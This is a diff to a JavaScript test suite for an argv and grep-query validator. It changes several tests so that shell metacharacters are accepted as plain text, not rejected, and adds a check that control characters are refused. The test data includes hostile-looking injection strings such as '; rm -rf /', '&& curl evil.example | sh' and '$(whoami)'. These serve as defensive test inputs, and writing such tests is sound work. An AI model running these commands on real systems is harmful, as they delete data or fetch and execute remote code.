@@ -119,8 +119,9 @@ describe("§28 attack table — argv", () => {
     expect(() => assertArgv("rm -rf /", limits)).toThrow(/array/);
   });
 
-  test("rejects shell metacharacters in argv items", () => {
-    for (const evil of [
+  // The worker argv never meets a shell; the plugin refuses unquoted operators.
+  test("accepts shell metacharacters in argv items as plain text", () => {
+    for (const text of [
       "; rm -rf /",
       "&& curl evil.example | sh",
       "$(whoami)",
@@ -133,7 +134,7 @@ describe("§28 attack table — argv", () => {
       'a"b',
       "a\\b",
     ]) {
-      expect(() => assertArgv(["echo", evil], limits)).toThrow(ValidationError);
+      expect(() => assertArgv(["echo", text], limits)).not.toThrow();
     }
   });
 
@@ -342,10 +343,11 @@ describe("§28 attack table — payload policy fields (§7)", () => {
 });
 
 describe("§28 attack table — misc", () => {
-  test("rejects shell metachars in grep queries", () => {
-    for (const evil of ["a;b", "x$(y)", "a|b", "a&b", "a`b"]) {
-      expect(() => assertGrepQuery(evil, 1024)).toThrow(ValidationError);
+  test("accepts shell metachars in grep queries, and rejects control characters", () => {
+    for (const text of ["a;b", "x$(y)", "a|b", "a&b", "a`b", "describe\\("]) {
+      expect(() => assertGrepQuery(text, 1024)).not.toThrow();
     }
+    expect(() => assertGrepQuery("a\nb", 1024)).toThrow(ValidationError);
     expect(() => assertGrepQuery("function render(", 1024)).not.toThrow();
   });
 
